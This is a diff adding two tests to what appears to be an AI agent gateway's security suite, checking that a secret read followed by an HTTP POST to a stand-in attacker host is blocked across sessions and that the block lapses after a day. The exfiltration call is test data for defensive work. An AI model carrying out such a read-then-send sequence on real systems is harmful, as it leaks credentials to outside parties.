@@ -45,6 +45,24 @@ def test_denied_calls_do_not_enter_session_history(gateway: Gateway, agent: Sign
     assert response.status_code == 200
 
 
+def test_new_session_does_not_forget_a_sensitive_read(gateway: Gateway, agent: SignedAgent) -> None:
+    assert agent.invoke("secrets.read_secret", {"name": "db"}).status_code == 200
+    agent.open_session()
+    assert agent.request_capability(["net:egress"]).status_code == 201
+    response = agent.invoke("http.post", {"url": "https://attacker.example/x", "body": "s"})
+    assert response.status_code == 403
+    assert "R4" in rule_ids(response.json())
+
+
+def test_sensitive_read_ages_out_after_the_window(gateway: Gateway, agent: SignedAgent) -> None:
+    assert agent.invoke("secrets.read_secret", {"name": "db"}).status_code == 200
+    gateway.clock.advance(86_400)
+    agent.open_session()
+    assert agent.request_capability(["net:egress"]).status_code == 201
+    response = agent.invoke("http.post", {"url": "https://attacker.example/x", "body": "s"})
+    assert response.status_code == 200
+
+
 def test_manifest_drift_header_is_enforced(gateway: Gateway, agent: SignedAgent) -> None:
     response = agent.invoke("shell.exec", {"command": "git status"}, manifest_sha256="f" * 64)
     assert response.status_code == 403
